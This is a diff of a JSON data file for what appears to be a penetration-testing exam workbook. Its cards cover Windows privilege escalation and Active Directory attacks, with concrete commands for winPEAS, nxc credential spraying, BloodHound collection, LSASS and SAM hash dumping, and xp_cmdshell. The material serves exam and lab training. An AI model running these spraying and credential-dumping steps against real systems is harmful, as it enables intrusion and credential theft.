@@ -12885,7 +12885,7 @@
     "why": "the output, section by section, routed to its card"
    }
   ],
-  "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py.",
+  "install": "peasread 2.2 is your own parser (~/peasread, on PATH) and reads both linPEAS and winPEAS. It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 30] [--lhost IP --lport N]. It prints START HERE (quick wins) then THEN CHECK THESE, each lead with the commands to paste (your tun0 address filled in), how you know it worked and what to try if not; KEEP IN MIND; kernel CVEs last. Writes <file>.html (copy buttons, tick off leads), .clean.txt and .json beside the capture. Replaces peas2json.py and json2html.py.",
   "workflow": true
  },
  {
@@ -13076,7 +13076,7 @@
   ],
   "tools": [],
   "links": [],
-  "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py."
+  "install": "peasread 2.2 is your own parser (~/peasread, on PATH) and reads both linPEAS and winPEAS. It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 30] [--lhost IP --lport N]. It prints START HERE (quick wins) then THEN CHECK THESE, each lead with the commands to paste (your tun0 address filled in), how you know it worked and what to try if not; KEEP IN MIND; kernel CVEs last. Writes <file>.html (copy buttons, tick off leads), .clean.txt and .json beside the capture. Replaces peas2json.py and json2html.py."
  },
  {
   "id": "v3-sa-29",
@@ -15458,7 +15458,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Low-privilege user, local or domain - record it in Evidence and go to the low-privilege card.",
+    "when": "Low-privilege user, local or domain - record it in the relevant row’s Output and go to the low-privilege card.",
     "next": "v4-ad-lowpriv"
    },
    {
@@ -15567,8 +15567,8 @@
     "section": "FLAG"
    },
    {
-    "cmd": "cmd /c \"type <PATH> & whoami & hostname & ipconfig\"",
-    "explanation": "Type the path it printed: flag, user, host and IP in one screenshot. cmd /c so it runs from cmd and from evil-winrm",
+    "cmd": "cmd /c type \"<PATH>\"\nwhoami\nhostname\nipconfig",
+    "explanation": "Replace <PATH> with the file path from the previous row. Keep the quotes around it, then run the four lines in order.",
     "section": "FLAG"
    },
    {
@@ -15579,10 +15579,10 @@
    },
    {
     "cmd": "systeminfo",
-    "explanation": "OS version, build and architecture, plus the installed hotfixes - the basis for any kernel path",
+    "explanation": "Shows the OS build and installed hotfixes when the session has access. Save any access error in Output.",
     "section": "SYSTEM",
     "accessNote": {
-     "winrm": "often denied over WinRM (network logon) - the lines above give the version and build"
+     "winrm": "This query can return Access denied in a WinRM session."
     }
    }
   ],
@@ -15633,12 +15633,12 @@
     "need": "shell"
    }
   ],
-  "expected": "whoami /all shows your SID, group memberships and the privilege table. systeminfo shows the build and hotfix list. net user / net localgroup administrators list the local accounts and admins. tasklist /svc and netstat map processes and connections. Nothing here should error on a normal shell.",
+  "expected": "whoami /all shows your SID, group memberships and the privilege table. When permitted, systeminfo shows the build and hotfix list. net user / net localgroup administrators list the local accounts and admins. tasklist /svc and netstat map processes and connections. Access denied is a possible result for a low-privilege session. Save it in the affected row’s Output.",
   "interpretation": "This is orientation, not exploitation: its job is to point you at the right follow-up card, so read it for direction rather than expecting a win. The highest-value line is the privilege table - SeImpersonate, SeBackup, SeDebug or SeLoadDriver each select a specific exploitation card. Membership in Administrators but running at medium integrity is a UAC situation, not a dead end. Antivirus and third-party services in tasklist tell you what may eat your payloads later. The one trap is reading absence as safety: a quiet enumeration only means the easy signals are not here, not that the host is unescalatable - work the specific vectors next.\n\nRead your own token before trying anything: whoami /priv decides the route, and two of the nine challenge-lab standalones had no SeImpersonatePrivilege at all, which rules out the whole potato family before you start. Note also that a privilege listed as Disabled is still yours - the exploit enables it - so only a privilege that is absent from the list is genuinely unavailable.\n\nRead the account list for pairs. A user called dave alongside daveadmin is the course’s own example: the second account is the privileged one, and the password you already have is often reused on it. Note also that runas needs a GUI - from a bind, reverse or WinRM shell it will not give you a session, so spend a found credential through RDP or evil-winrm instead. The three questions from the services intro apply here too: a missing patch is a known vulnerability, a service path, AlwaysInstallElevated setting or token privilege is a misconfiguration, a password in a file or the registry is a credential - and on the exam the misconfiguration and credential routes land far more often than the kernel one.",
   "decision": [
    {
     "set": "done_find",
-    "when": "A specific lead surfaced (a notable privilege, group, process or service) - jump to the matching card. Record it in Evidence, then: SeBackupPrivilege exploitation."
+    "when": "A specific lead surfaced (a notable privilege, group, process or service) - jump to the matching card. Record it in the relevant row’s Output, then: SeBackupPrivilege exploitation."
    },
    {
     "set": "done_none",
@@ -15743,9 +15743,9 @@
     "section": "NETWORK"
    },
    {
-    "cmd": "Get-ChildItem C:\\ -Directory -Force -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Name",
+    "cmd": "cmd /c dir /a:d /b C:\\",
     "section": "FILES",
-    "explanation": "Top-level C:\\ folders. Anything that is not stock Windows (Users, Windows, Program Files, Program Files (x86), ProgramData, PerfLogs) is almost always there on purpose - a custom first-level folder is a loot or privesc lead. cd in and read it before anything else."
+    "explanation": "List top-level directories on C: by name. This row works from cmd and PowerShell."
    }
   ],
   "seeAlso": [
@@ -15906,7 +15906,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A Kerberoast hash cracked, a stored credential found, or the spray hit another host - record it in Evidence and run the new-credential loop.",
+    "when": "A Kerberoast hash cracked, a stored credential found, or the spray hit another host - record it in the relevant row’s Output and run the new-credential loop.",
     "next": "v3-ad-newcred-loop"
    },
    {
@@ -16043,7 +16043,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A password, hash or stored credential that works for a higher-privileged account - use it (runas/savecred, PTH, or straight login). Record it in Evidence."
+    "when": "A password, hash or stored credential that works for a higher-privileged account - use it (runas/savecred, PTH, or straight login). Record it in the relevant row’s Output."
    },
    {
     "set": "done_none",
@@ -16308,7 +16308,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "The listener has a shell and whoami says nt authority\\system - you are done escalating on this host. Record it in Evidence, then: proof.txt and Windows post-exploitation."
+    "when": "The listener has a shell and whoami says nt authority\\system - you are done escalating on this host. Record it in the relevant row’s Output, then: proof.txt and Windows post-exploitation."
    },
    {
     "set": "review",
@@ -16735,7 +16735,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Hives dumped and secretsdump produced the local hashes - pass-the-hash as Administrator. Record it in Evidence, then: SeDebugPrivilege exploitation."
+    "when": "Hives dumped and secretsdump produced the local hashes - pass-the-hash as Administrator. Record it in the relevant row’s Output, then: SeDebugPrivilege exploitation."
    },
    {
     "set": "review",
@@ -16832,7 +16832,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "LSASS dumped and parsed into hashes or plaintext - use them here and test reuse elsewhere. Record it in Evidence."
+    "when": "LSASS dumped and parsed into hashes or plaintext - use them here and test reuse elsewhere. Record it in the relevant row’s Output."
    },
    {
     "set": "review",
@@ -16937,7 +16937,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A privileged group plus a working technique for it (hash dump) - escalate and record the result. Record it in Evidence."
+    "when": "A privileged group plus a working technique for it (hash dump) - escalate and record the result. Record it in the relevant row’s Output."
    },
    {
     "set": "done_none",
@@ -16966,7 +16966,7 @@
    {
     "cmd": "",
     "step": true,
-    "explanation": "Situational awareness first (Task 1). Come here once you know you're low-priv and need to enumerate.",
+    "explanation": "Start with Windows situational awareness. Come here once you know you're low-priv and need to enumerate.",
     "links": [
      [
       "v3-wpe-0",
@@ -17035,7 +17035,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A highlighted or reported vector you can act on - take it to the matching service, token or credential card. Record it in Evidence, then: Service misconfigurations."
+    "when": "A highlighted or reported vector you can act on - take it to the matching service, token or credential card. Record it in the relevant row’s Output, then: Service misconfigurations."
    },
    {
     "set": "done_none",
@@ -17155,30 +17155,47 @@
    },
    {
     "cmd": "cmd /c \"%TEMP%\\wp.exe > %TEMP%\\wp.txt 2>&1\"",
-    "explanation": "Full run into wp.txt (5-10 min). The same line works in evil-winrm, a cmd shell and RDP",
-    "section": "RUN"
+    "explanation": "Run in the foreground when your session can wait. winPEAS may take several minutes; output goes to wp.txt.",
+    "section": "RUN",
+    "route": [
+     "PowerShell (evil-winrm)",
+     "RDP"
+    ]
+   },
+   {
+    "cmd": "powershell -NoProfile -Command \"$p = Start-Process -FilePath (Join-Path $env:TEMP 'wp.exe') -RedirectStandardOutput (Join-Path $env:TEMP 'wp.txt') -RedirectStandardError (Join-Path $env:TEMP 'wp.err') -PassThru; $p.Id\"",
+    "explanation": "cmd reverse shell: start winPEAS separately so the prompt returns immediately. The printed PID identifies this run. Output goes to wp.txt and errors to wp.err.",
+    "section": "RUN",
+    "route": "cmd (rev shell)"
    },
    {
     "cmd": "cmd /c \"start /b %TEMP%\\wp.exe > %TEMP%\\wp.txt 2>&1\"",
-    "explanation": "Background it so the rev shell prompt comes back; dir %TEMP%\\wp.txt to watch it grow",
+    "explanation": "Use when PowerShell is unavailable. Starts the scan without waiting in a cmd shell; watch wp.txt and use STOP if needed.",
     "section": "RUN",
     "route": "cmd (rev shell)",
     "fallback": true,
-    "useWhen": "a cmd rev shell and you want the prompt back while it runs"
+    "useWhen": "PowerShell cannot start the separate process"
    },
    {
     "cmd": "cmd /c \"%TEMP%\\wp.exe fast > %TEMP%\\wp.txt 2>&1\"",
     "explanation": "fast skips the slow filesystem searches",
     "section": "RUN",
     "fallback": true,
-    "useWhen": "you are time-boxed"
+    "useWhen": "you are time-boxed",
+    "route": [
+     "PowerShell (evil-winrm)",
+     "RDP"
+    ]
+   },
+   {
+    "cmd": "tasklist /FI \"IMAGENAME eq wp.exe\"",
+    "explanation": "Check whether winPEAS is still running. Run from a second session on the same host if the current prompt is busy.",
+    "section": "RUN"
    },
    {
     "cmd": "cmd /c \"taskkill /F /IM wp.exe\"",
-    "explanation": "Kill it and read what it wrote so far",
-    "section": "RUN",
-    "fallback": true,
-    "useWhen": "hung >10 min"
+    "explanation": "STOP a running winPEAS scan from a second session on the same host. The output already written to wp.txt remains available.",
+    "section": "RUN"
    },
    {
     "cmd": "cmd /c \"type %TEMP%\\wp.txt | findstr /i /c:\\\"SeImpersonate\\\" /c:\\\"SeBackup\\\" /c:\\\"SeRestore\\\" /c:\\\"AlwaysInstallElevated\\\" /c:\\\"Unquoted\\\" /c:\\\"Modifiable\\\" /c:\\\"password\\\" /c:\\\"cmdkey\\\"\"",
@@ -17196,6 +17213,12 @@
     "explanation": "RDP: straight into ~/evil on Kali",
     "section": "READ",
     "route": "RDP"
+   },
+   {
+    "cmd": "peasread wp.txt; xdg-open wp.html",
+    "explanation": "[KALI, in ~/evil] START HERE lists the quick wins, THEN CHECK THESE the leads that need one check, each with the commands to paste; CVE version matches last. The HTML report opens with copy buttons and a tick box per lead",
+    "section": "READ",
+    "env": "kali"
    },
    {
     "cmd": "",
@@ -17389,7 +17412,7 @@
     "why": "When winPEAS turns up nothing, try these"
    }
   ],
-  "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py.",
+  "install": "peasread 2.2 is your own parser (~/peasread, on PATH) and reads both linPEAS and winPEAS. It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 30] [--lhost IP --lport N]. It prints START HERE (quick wins) then THEN CHECK THESE, each lead with the commands to paste (your tun0 address filled in), how you know it worked and what to try if not; KEEP IN MIND; kernel CVEs last. Writes <file>.html (copy buttons, tick off leads), .clean.txt and .json beside the capture. Replaces peas2json.py and json2html.py.",
   "workflow": true,
   "pickerLabel": "I am on the box via",
   "pickerAll": "show all",
@@ -17705,7 +17728,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "PowerUp returned an AbuseFunction, or Seatbelt turned up a saved cred / autologon / SeImpersonate: go to the card for the finding and screenshot the Evidence line (AbuseFunction, cmdkey entry or SeImpersonate privilege)"
+    "when": "PowerUp returned an AbuseFunction, or Seatbelt turned up a saved cred / autologon / SeImpersonate: go to the card for the finding and capture the relevant output line (AbuseFunction, cmdkey entry or SeImpersonate privilege)"
    },
    {
     "set": "done_none",
@@ -17849,7 +17872,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A localhost-only service forwarded out and reachable from Kali - enumerate it as a fresh target. Record it in Evidence, then: Windows situational awareness."
+    "when": "A localhost-only service forwarded out and reachable from Kali - enumerate it as a fresh target. Record it in the relevant row’s Output, then: Windows situational awareness."
    },
    {
     "set": "done_none",
@@ -18051,7 +18074,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A SYSTEM/high-priv service you can modify AND restart - build the payload and take it to exploitation. Record it in Evidence, then: Token & privilege abuse."
+    "when": "A SYSTEM/high-priv service you can modify AND restart - build the payload and take it to exploitation. Record it in the relevant row’s Output, then: Token & privilege abuse."
    },
    {
     "set": "done_none",
@@ -18168,7 +18191,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Unquoted path plus a writable intermediate directory plus restart rights, and your binary ran - shell as the service account. Record it in Evidence, then: Registry autorun exploitation."
+    "when": "Unquoted path plus a writable intermediate directory plus restart rights, and your binary ran - shell as the service account. Record it in the relevant row’s Output, then: Registry autorun exploitation."
    },
    {
     "set": "done_none",
@@ -18268,7 +18291,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A higher-priv process loads a hijackable DLL from a directory you can write, and your DLL ran - shell obtained. Record it in Evidence, then: Privileged group abuse."
+    "when": "A higher-priv process loads a hijackable DLL from a directory you can write, and your DLL ran - shell obtained. Record it in the relevant row’s Output, then: Privileged group abuse."
    },
    {
     "set": "done_none",
@@ -18360,7 +18383,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A SYSTEM/admin task whose script or binary you can overwrite, and which will run again - plant the payload and wait for the trigger. Record it in Evidence."
+    "when": "A SYSTEM/admin task whose script or binary you can overwrite, and which will run again - plant the payload and wait for the trigger. Record it in the relevant row’s Output."
    },
    {
     "set": "done_none",
@@ -18458,7 +18481,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A writable HKLM autorun binary plus a privileged login that triggered it - shell caught. Record it in Evidence, then: Internal services on localhost."
+    "when": "A writable HKLM autorun binary plus a privileged login that triggered it - shell caught. Record it in the relevant row’s Output, then: Internal services on localhost."
    },
    {
     "set": "done_none",
@@ -18560,7 +18583,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "BOTH keys read 0x1 - build the MSI and install it for SYSTEM. Record it in Evidence."
+    "when": "BOTH keys read 0x1 - build the MSI and install it for SYSTEM. Record it in the relevant row’s Output."
    },
    {
     "set": "done_none",
@@ -18689,7 +18712,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A credible missing-patch exploit matched to this exact build - stage a tested binary and try it last. Record it in Evidence."
+    "when": "A credible missing-patch exploit matched to this exact build - stage a tested binary and try it last. Record it in the relevant row’s Output."
    },
    {
     "set": "done_none",
@@ -19966,6 +19989,11 @@
    {
     "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
     "explanation": "As soon as the given credential validates: collect BloodHound now and let it run while you work the foothold. Import the zip, mark the user Owned, look at Shortest Paths from Owned Principals - the paths in 6 Spray & Paths start from this data"
+   },
+   {
+    "cmd": "nxc winrm '<TARGET_IP>' -u '<USER>' -p '<PASSWORD>' -d '<DOMAIN>'",
+    "explanation": "Use the selected Workbook host and one password credential from Active cred. If WinRM accepts the sign-in, record WinRM and Accepted below.",
+    "singlePassword": true
    }
   ],
   "expected": "Example: MS01 accepted the domain account over SMB. Direct DC authentication remains unverified.",
@@ -20043,7 +20071,7 @@
   "env": "kali",
   "title": "Authenticated host and service enumeration",
   "objective": "Record the authentication and local administrator results for the selected machine. Each machine has its own completion status.",
-  "description": "One validated domain credential rarely has the same rights everywhere. This is the step that finds the host where you are unexpectedly an admin.",
+  "description": "Choose the route that matches the credential in Loot. A domain account can use the quick nxc_plus pass across assigned hosts. A local-only SAM account or hash uses the SMB --local-auth line so it is not tried against domain accounts.",
   "prereqs": [
    {
     "text": "Credential selected in Loot",
@@ -20056,20 +20084,15 @@
   ],
   "commands": [
    {
-    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --spray",
-    "explanation": "Step one, the set in one line: where does this credential authenticate ([+]) and where is it local admin ((Pwn3d!))? $ALL_IPS is the assigned IPs only - never a /24 on the exam, that is outside scope"
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --spray --no-nmap --no-enum --no-deleg -w 3",
+    "explanation": "DOMAIN credential only: one account across the assigned hosts. This auth pass skips nmap and follow-up enumeration modules, with three workers to reduce tunnel load. It still tests domain and local authentication. Record [+] and Pwn3d! by host and protocol; use the matching card for deeper checks."
    },
    {
-    "cmd": "nxc smb $ALL_IPS -u user -p 'password' -d domain.local --continue-on-success",
-    "explanation": "Fallback: plain nxc if nxc_plus is missing or errors. Same question over SMB only."
-   },
-   {
-    "cmd": "nxc_plus -t $IP -u user -p 'password' -d domain.local",
-    "explanation": "Step two, per host: nxc_plus runs nmap plus every protocol (smb, ssh, ldap, winrm, rdp, mssql, ftp, wmi, vnc, nfs) with the credential, then the modules - shares, signing, SAM/LSA if admin, GPP, Kerberoast. It is the single-host deep pass, not the spray - read its output before touching anything by hand",
-    "note": "Sweeping every protocol against one host can take several minutes on a slow lab box — measured over 150s against a Windows member server. That is the tool working, not a hang."
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' --local-auth --continue-on-success",
+    "explanation": "LOCAL-only account or NT hash: check SMB reuse on the assigned hosts without a domain authentication attempt. The Active hash becomes -H automatically. Record each accepted host and Pwn3d! marker; then triage that host for other open login services."
    }
   ],
-  "expected": "A [+] per host you can authenticate to, with \"(Pwn3d!)\" appended where the account is a local admin. Protocols that refuse the credential simply return [-].",
+  "expected": "Choose one command for this credential scope. Record the account, each assigned host and service tested, accepted logins, Pwn3d! markers, explicit rejections and timeouts separately.",
   "interpretation": "(Pwn3d!) on any host is the single most valuable finding in this phase — it means code execution, and usually credentials in memory. The moment you see (Pwn3d!) on any host, stop enumerating and dump that host — local admin is code execution and almost always more credentials, and those creds open the next box faster than finishing the LDAP and Kerberos sweep will. Come back to the rest of the domain-wide steps afterward. A [+] without (Pwn3d!) still matters: it confirms the account is a valid domain principal on that box. Record which protocols answered on which host; WinRM or RDP access decides how you will return later.",
   "decision": [
    {
@@ -20093,6 +20116,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "nxc_plus -t $IP -u user -p 'password' -d domain.local --nmap-top 50000 -w 3 --target-workers 1",
+    "explanation": "Optional deeper pass on one reachable host after a useful quick result. Caps its service scan at the top 50,000 TCP ports and uses three workers. It can still take time through a pivot; use the selected-host cards when the route is fragile."
+   },
    {
     "cmd": "nxc smb $IP -u user -p 'password' -d domain.local",
     "explanation": "One host, one protocol, one answer - what step one already told you for this IP. Only worth typing when you want to re-check a single box after a change"
@@ -20422,12 +20449,12 @@
     "need": "target"
    }
   ],
-  "expected": "secretsdump prints SAM hashes as user:rid:lm:nt, then cached domain credentials as $DCC2$ lines, then LSA secrets. cmdkey /list prints each stored credential's target and type, or states there are no stored credentials. The systeminfo line shows WORKGROUP or a real domain name. nltest returns the DC name and site, or ERROR_NO_SUCH_DOMAIN.",
+  "expected": "secretsdump prints SAM hashes as user:rid:lm:nt, then cached domain credentials as $DCC2$ lines, then LSA secrets. The host-identification output shows the current account, computer name, and network configuration when those commands succeed.",
   "interpretation": "The ./ prefix is local authentication: present a local account with a domain prefix and you get a logon failure that reads exactly like a wrong password. On the privilege question, be more precise than the blanket rule. lsadump::sam reads the locked SAM hive and genuinely does need SYSTEM. privilege::debug and sekurlsa::logonpasswords need SeDebugPrivilege, which a local administrator holds from an elevated, high-integrity prompt - the claim that mimikatz always needs SYSTEM is true of a non-elevated admin shell, which is what you get by default over RDP, and that is where the confusion comes from. When LSASS access does fail, mimikatz reports an acquireLSA handle-on-memory error rather than printing nothing, so the error text tells you which problem you have. The more likely obstacle is AV: mimikatz.exe is among the most heavily signatured binaries in existence and is routinely deleted on write or on execution, so a file that vanishes is the expected failure and not a transfer fault - fall back to the remote dump or the saved-hive route, neither of which touches LSASS. That also marks the boundary of what this card can get you: only the LSASS commands reach a logged-on domain user's in-memory material, which is precisely why they are the ones that get blocked. Capture evidence as you go - the whoami output, the host's IP configuration and the dumped material together, on the host they came from - because reconstructing which hash came from which box at hour eight does not work. Then take every credential back through the new-credential loop.\n\nSame order as the standalone card: flag and screenshot, then every credential store rather than the first that works, then what this host reaches. On the AD set the difference is what happens next - everything you pull here gets sprayed across the domain immediately rather than filed, because a local administrator hash on one member server is frequently the local administrator on the next.",
   "decision": [
    {
     "set": "done_find",
-    "when": "Shell, flag, dump and spray all done and something new works somewhere. Record it in Evidence and file every hit in Loot with the box it works on. If it works on the DC - go there now. Otherwise work the box it opened.",
+    "when": "Shell, flag, dump and spray all done and something new works somewhere. Record it in the relevant row’s Output and file every hit in Loot with the box it works on. If it works on the DC - go there now. Otherwise work the box it opened.",
     "next": "v3-ad-newcred-loop"
    },
    {
@@ -20942,13 +20969,13 @@
   "phase": "AD Set: 5 Find next host",
   "env": "kali",
   "kind": "check",
-  "title": "Triage the next host — what can my creds reach?",
-  "objective": "Know which services the next host runs and which of them accept the credential you hold, before you pick how to get on it.",
-  "description": "The next host is a new workspace. One top-ports scan through the tunnel for service discovery, then the Active cred against every login protocol it runs. A credential that works is the way in - not a CVE.",
+  "title": "Triage the selected host — what can my creds reach?",
+  "objective": "Identify open services on the selected DC or member host, then record which ones accept the Active credential and whether it has admin rights.",
+  "description": "Select the assigned host in Host order. Scan its address, then test the Active credential only on login services the scan found. Repeat this host check on the DC and each member server. Domain-wide cards need one pass per domain.",
   "prereqs": [
    {
-    "text": "Open ports recorded for each host",
-    "need": "scan"
+    "text": "Selected assigned host address and a working route to it",
+    "need": "hosts"
    },
    {
     "text": "A validated domain credential",
@@ -20957,31 +20984,30 @@
   ],
   "commands": [
    {
-    "cmd": "nmap -sT -Pn --top-ports 1000 $IP -oA scans/top-$IP",
-    "explanation": "One scan, service discovery only, on the new workspace so $IP is the next host: a connect scan because SYN and ping do not cross the Ligolo route. Import the XML in the Services panel so the host's ports light up"
+    "cmd": "mkdir -p scans && nmap -sT -Pn --top-ports 1000 $IP -oA scans/top-$IP",
+    "explanation": "Scan the selected host. The command creates scans/ before writing the XML. Use TCP connect and -Pn when a tunnel cannot carry SYN or ICMP. Import the XML in Services, then run only the login checks whose ports are open."
    }
   ],
-  "expected": "The scan lists the open ports. Each nxc line prints [+] for an accepted login, (Pwn3d!) for local admin, or [-] STATUS_LOGON_FAILURE / a refused connection; nxc_plus prints the same per protocol in one run.",
+  "expected": "For each selected host, record open login ports, the account tested, each service response and any Pwn3d! or admin marker. A [+] confirms authentication only to that service.",
   "interpretation": "Credential reuse is how the next host in an AD set usually opens: the account you just took, or one from the spray, is accepted on SMB, WinRM, MSSQL, RDP or SSH. [+] without Pwn3d! on SMB still means a valid login - read shares and try WinRM and RDP, which only need the Remote Management / Remote Desktop group. An MSSQL login is a door through xp_cmdshell. A protocol that refuses the connection is a closed port, not a wrong credential. Nothing accepted means this host waits for a better credential, not that it needs an exploit.",
   "decision": [
    {
     "set": "done_find",
-    "when": "A protocol accepts the credential ([+] or Pwn3d!) - that is a door. Record it in Evidence and open it with the door card.",
-    "next": "v4-ad-foothold"
-   },
-   {
-    "set": "done_find",
-    "when": "MSSQL accepts the login - record it in Evidence and go to the MSSQL exploit card for xp_cmdshell.",
+    "when": "MSSQL accepts the login. Record the host, service and account, then verify SQL privileges on the MSSQL card before attempting command execution.",
     "next": "v6-exp-mssql"
    },
    {
+    "set": "done_find",
+    "when": "SMB, WinRM, RDP or SSH accepts the login. Record the exact service result and privilege marker, then confirm an actual session on the foothold card.",
+    "next": "v4-ad-foothold"
+   },
+   {
     "set": "done_none",
-    "when": "Scanned, every protocol refused this credential - COMPLETE for now; get a new credential from the spray or the domain paths and come back.",
-    "next": "v3-ad-newcred-loop"
+    "when": "Every open login service tested on this host explicitly rejected this credential. Record the host, protocol and response. Try another known credential or follow the spray/path branch."
    },
    {
     "set": "review",
-    "when": "The scan through the tunnel is incomplete or the route drops - check the Ligolo session and re-run the scan."
+    "when": "A port or route timed out, or the scan was incomplete. Keep that service unknown and repair the route before interpreting authentication."
    }
   ],
   "seeAlso": [
@@ -21003,32 +21029,28 @@
   "alternatives": [
    {
     "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
-    "explanation": "SMB with the Active cred. [+] is a valid login (read the shares); (Pwn3d!) is local admin - psexec"
+    "explanation": "If TCP 445 is open: SMB with the Active cred. [+] confirms a login; (Pwn3d!) indicates local admin. Record both outcomes separately."
    },
    {
     "cmd": "nxc winrm $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
-    "explanation": "WinRM (5985). (Pwn3d!) here means evil-winrm gives you a shell"
+    "explanation": "If TCP 5985 or 5986 is open: check WinRM with the Active cred. Confirm the actual shell and rights before choosing the foothold card."
    },
    {
     "cmd": "nxc mssql $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
-    "explanation": "MSSQL (1433). A valid login is the classic AD-set door: xp_cmdshell, see the MSSQL exploit card"
+    "explanation": "If TCP 1433 is open: check MSSQL. A valid SQL login does not establish command execution; inspect SQL privileges on the MSSQL card."
    },
    {
     "cmd": "nxc rdp $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
-    "explanation": "RDP (3389). [+] means the account may log on over RDP - xfreerdp3 for a desktop"
+    "explanation": "If TCP 3389 is open: check RDP. Confirm a desktop session before recording an interactive foothold."
    },
    {
     "cmd": "nxc ssh $IP -u '<USER>' -p '<PASS>'",
-    "explanation": "SSH (22), on a Linux or OpenSSH-for-Windows host. No -d: nxc ssh takes the bare username"
-   },
-   {
-    "cmd": "nxc_plus -t $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
-    "explanation": "The wrapper for all of the above: the same credential against every protocol the host runs, domain and local pass, in one run"
+    "explanation": "If TCP 22 is open: check SSH. Use the bare username and confirm whether the account needs a domain-qualified form."
    },
    {
     "cmd": "",
     "step": true,
-    "explanation": "This is credentialed triage on an AD member server, not CVE hunting. For unauthenticated port-scan + version + exploit, go to Standalone Recon / Service Enum tabs; they're better organised there. CVE hunting on an AD box is a last resort - try credential reuse first (6 Spray & Paths), BloodHound paths, and known AD attacks.",
+    "explanation": "This check applies to the selected DC or member server. Test credentials on its open services, record the exact result, then open the matching foothold or service card. If no credential works, use 6 Spray & Paths before considering service exploitation.",
     "links": [
      [
       "v3-sa-0",
@@ -21047,7 +21069,7 @@
   "phase": "AD Set: 5 Find next host",
   "env": "kali",
   "title": "BloodHound collection and relationship analysis",
-  "objective": "Collect the domain graph and read the shortest path from what you hold to Domain Admin.",
+  "objective": "Record the collection artifact, source, time and coverage.",
   "description": "Moved early: ten minutes in the graph routinely saves an hour of guessing which host to attack next. Collect as your validated user, then re-collect later as any account you gain.",
   "prereqs": [
    {
@@ -21061,36 +21083,26 @@
   ],
   "commands": [
    {
+    "cmd": "ip route get $DC_IP",
+    "explanation": "Check how Kali reaches the recorded DC. The route must lead through the active exam VPN or pivot. If it points through the wrong interface, fix connectivity before collecting.",
+    "section": "SETUP"
+   },
+   {
+    "cmd": "dig +time=2 +tries=1 @$DC_IP _ldap._tcp.dc._msdcs.<DOMAIN> SRV",
+    "explanation": "Confirm the recorded DC answers the domain's LDAP SRV lookup on DNS port 53. A timeout means the collector's -ns lookup will also time out. Check the DC IP, route and tunnel before retrying.",
+    "section": "SETUP"
+   },
+   {
     "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip",
     "explanation": "Collects the graph from Kali and writes a zip. This is the LEGACY collector: the zip loads in Atlas Paths and legacy BloodHound 4.x, but BloodHound CE's File Ingest rejects it - for CE collect with bloodhound-ce-python (below)",
     "section": "FROM KALI"
    },
    {
-    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d <DOMAIN> -ns <DC_IP> --dns-tcp -c All --zip",
-    "explanation": "--dns-tcp is what makes collection work through a tunnel: DNS over UDP does not survive a SOCKS pivot. Over a Ligolo pivot: Kerberos SRV lookups can time out intermittently. If bloodhound-python hangs or errors with dns.resolver.LifetimeTimeout, just re-run - NTLM fallback is reliable. The clock-skew fix (see 1 Breach Resolve names) is still worth doing once.",
-    "section": "FROM KALI",
-    "fallback": true,
-    "useWhen": "you collect through a tunnel - DNS over UDP does not survive it",
-    "links": [
-     [
-      "v3-ade-0",
-      "Resolve names and sync time"
-     ]
-    ]
-   },
-   {
     "cmd": "bloodhound-ce-python -u 'user' -p 'password' -d domain.local -ns $DC_IP --dns-tcp -c All --zip",
